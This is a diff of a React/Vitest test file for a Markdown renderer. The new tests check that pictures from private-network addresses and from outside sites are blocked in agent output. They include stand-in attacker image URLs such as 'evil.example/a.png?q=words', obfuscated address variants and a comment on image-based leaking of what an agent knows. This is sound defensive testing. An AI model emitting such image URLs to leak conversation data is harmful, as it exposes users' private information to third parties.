@@ -11,10 +11,13 @@
  * See the License for the specific language governing permissions and
  * limitations under the License.
  */
+import type { ReactNode } from 'react';
 import { renderToStaticMarkup } from 'react-dom/server';
-import { describe, expect, it } from 'vitest';
+import { describe, expect, it, vi } from 'vitest';
+import { renderMarkdownBlocks } from '../agents/markdown';
 import { cpuTime } from '../fixtures/cpuTime';
 import { prDetail } from './fixtures/pullRequest';
+import hljs from './highlight';
 import MarkdownBody, { changedSpan, CodeReferenceCard, FromChat, linkIssueNumbers, markdownBlocks, parseGitHubCodePermalink, referenceCardItem, toggleMarkdownTask } from './MarkdownBody';
 
 describe('suggested changes', () => {
@@ -401,7 +404,7 @@ describe('MarkdownBody', () => {
   });
 
   it('keeps angle-delimited image and linked-image destinations working', () => {
-    const html = renderToStaticMarkup(<MarkdownBody body={'![Diagram](<https://example.com/image(1).png>) '
+    const html = renderToStaticMarkup(<MarkdownBody posted body={'![Diagram](<https://example.com/image(1).png>) '
       + '[![Preview](<https://example.com/preview.png>)](<https://example.com/full(1)>)'} />);
     expect(html).toContain('<img class="md-image" src="https://example.com/image(1).png" alt="Diagram"/>');
     expect(html).toContain('<a class="md-image-link" href="https://example.com/full(1)"><img src="https://example.com/preview.png" alt="Preview"/></a>');
@@ -415,7 +418,7 @@ describe('MarkdownBody', () => {
       + `<img width="85" height="16" alt="Minor" src="${badge}" /></picture></sub> ${title}</a>`
       + '<!-- hidden metadata --><img alt="" src="https://example.com/row-spacer.svg" />';
     const body = `## Findings\n\n<p>${row(1, 'Handle missing values.')}<br>\n${row(2, 'Keep partial results.')} </p>`;
-    const html = renderToStaticMarkup(<MarkdownBody body={body} repository="owner/repo" />);
+    const html = renderToStaticMarkup(<MarkdownBody posted body={body} repository="owner/repo" />);
 
     expect(html).toContain(`<a href="${thread}1"><img class="md-image" src="${badge}" alt="Minor"/> Handle missing values.</a>`);
     expect(html).toContain(`<a href="${thread}2"><img class="md-image" src="${badge}" alt="Minor"/> Keep partial results.</a>`);
@@ -425,7 +428,7 @@ describe('MarkdownBody', () => {
 
   it('preserves formatted link text around an inline Markdown image', () => {
     const body = '[**See** ![Diagram](<https://example.com/diagram(1).png>) for details](<https://example.com/topic(1)>)';
-    const html = renderToStaticMarkup(<MarkdownBody body={body} />);
+    const html = renderToStaticMarkup(<MarkdownBody posted body={body} />);
 
     expect(html).toContain('<a href="https://example.com/topic(1)"><strong>See</strong> <img class="md-image" src="https://example.com/diagram(1).png" alt="Diagram"/> for details</a>');
   });
@@ -757,7 +760,7 @@ describe('ordinary web links', () => {
 
   it('does so for a picture’s description too', () => {
     const linked = '[![github.com/owner/repo](https://example.com/a.png)](https://evil.example/login)';
-    expect(renderToStaticMarkup(<MarkdownBody body={linked} />)).toContain('alt="https://evil.example/login"');
+    expect(renderToStaticMarkup(<MarkdownBody posted body={linked} />)).toContain('alt="https://evil.example/login"');
     for (const body of [linked, '![github.com/owner/repo](https://evil.example/login)']) {
       expect(words(renderToStaticMarkup(<MarkdownBody typed body={body} />))).toBe('https://evil.example/login');
     }
@@ -792,6 +795,45 @@ describe('a text made to be slow', () => {
   });
 });
 
+describe('what somebody made for whoever reads it', () => {
+  it('loads no picture from a plain address, such as one in the reader’s own network', () => {
+    const html = renderToStaticMarkup(<MarkdownBody posted body={'![Chart](http://192.168.1.1/a.png) <img src="http://127.0.0.1:8080/b.png" alt="Here">\n\n'
+      + '[![Badge](http://localhost/c.png)](https://example.com/) ![Fine](https://example.com/d.png)'} />);
+    expect(html.match(/<img[^>]*>/g)).toEqual(['<img class="md-image" src="https://example.com/d.png" alt="Fine"/>']);
+    expect(html).toContain('<a href="http://192.168.1.1/a.png">Chart</a>');
+    expect(html).toContain('<a href="http://127.0.0.1:8080/b.png">Here</a>');
+    expect(html).toContain('href="https://example.com/">Badge</a>');
+    // A browser passes over what's before the address and over breaks in it.
+    for (const written of ['![x]( http://192.168.1.1/a.png)', '<img src=" http://127.0.0.1:8080/b.png">', '<img src="ht&#10;tp://192.168.1.1/c.png">', '<img src="&#1;HTTP:192.168.1.1/d.png">']) {
+      expect(renderToStaticMarkup(<MarkdownBody posted body={written} />)).not.toContain('<img');
+    }
+  });
+
+  it('draws another site’s picture in posted words only: in others its address could tell that site what an agent knows', () => {
+    const shot = 'https://github.com/user-attachments/assets/1';
+    const body = `![Chart](https://evil.example/a.png?q=words) ![Shot](${shot}) ![Avatar](https://github.com@evil.example/b.png) ![Here](//evil.example/c.png)`;
+    const drawn = (text: ReactNode) => Array.from(renderToStaticMarkup(text).matchAll(/<img[^>]*? src="([^"]*)"/g), ([, src]) => src);
+    expect(drawn(<MarkdownBody body={body} />)).toEqual([shot]);
+    expect(drawn(renderMarkdownBlocks(body).map(block => block.node))).toEqual([shot]);
+    expect(drawn(<MarkdownBody posted body={body} />)).toEqual(['https://evil.example/a.png?q=words', shot, 'https://github.com@evil.example/b.png']);
+    expect(renderToStaticMarkup(<MarkdownBody body={body} />)).toContain('<a href="https://evil.example/a.png?q=words">Chart</a>');
+    expect(drawn(<MarkdownBody posted body={`<details><summary>More</summary>\n\n> ![Chart](https://example.com/a.png)\n\n</details>`} />)).toEqual(['https://example.com/a.png']);
+  });
+
+  it('finds out the language of a text’s first few code blocks, as it can have thousands', () => {
+    const guessed = vi.spyOn(hljs, 'highlightAuto');
+    const many = (count: number, block: (code: string) => string) => Array.from({ length: count }, (_, index) => block(`int a = ${index};`)).join('\n\n');
+    const fenced = (code: string) => `\`\`\`\n${code}\n\`\`\``;
+    for (const [count, block, times] of [[3_000, fenced, 10], [3_000, () => fenced('int a = 1;'), 1], [800, code => `<details><summary>One</summary>\n\n${fenced(code)}\n\n</details>`, 10],
+      [3_000, code => `> \`\`\`\n> ${code}\n> \`\`\``, 10], [3_000, code => `>     ${code}`, 10]] satisfies [number, (code: string) => string, number][]) {
+      guessed.mockClear();
+      expect(renderToStaticMarkup(<MarkdownBody body={many(count, block)} />).match(/<pre>/g)).toHaveLength(count);
+      expect(guessed).toHaveBeenCalledTimes(times);
+    }
+    guessed.mockRestore();
+  });
+});
+
 describe('words typed in a chat', () => {
   it('shows a diagram as its code, and in a card there a comment as if it was typed', () => {
     const body = '```mermaid\nflowchart LR\n A --> B\n```\n\n![Chart](https://pixel.example.com/b.png)';
@@ -811,7 +853,7 @@ describe('words typed in a chat', () => {
     expect(html).not.toContain('<img');
     expect(html).toContain('<a href="https://pixel.example.com/b.png">Chart</a>');
     // Elsewhere pictures still show.
-    expect(renderToStaticMarkup(<MarkdownBody body="![Chart](https://example.com/b.png)" />)).toContain('<img');
+    expect(renderToStaticMarkup(<MarkdownBody posted body="![Chart](https://example.com/b.png)" />)).toContain('<img');
   });
 
   it('links a pull request, commit or code lines by the repository they name', () => {
